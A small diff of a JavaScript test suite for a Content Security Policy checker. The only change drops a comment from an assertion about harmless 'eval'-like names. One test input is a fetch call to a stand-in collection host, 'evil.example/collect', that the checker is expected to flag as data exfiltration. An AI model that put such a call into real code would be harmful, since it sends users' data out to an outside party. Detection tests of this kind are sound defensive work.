@@ -47,7 +47,7 @@ describe('check-csp', () => {
     expect(checkJs('a.js', 'const f = new Function("return 1")')).toHaveLength(1);
     expect(checkJs('a.js', 'el.setAttribute("style","x")')).toHaveLength(1);
     expect(checkJs('a.js', 'fetch("https://evil.example/collect")')).toHaveLength(1);
-    expect(checkJs('a.js', 'const retrieval = x.eval; obj.evaluate(1)')).toEqual([]); // not eval(
+    expect(checkJs('a.js', 'const retrieval = x.eval; obj.evaluate(1)')).toEqual([]);
   });
 
   it('rejects data URLs and external imports in CSS', () => {
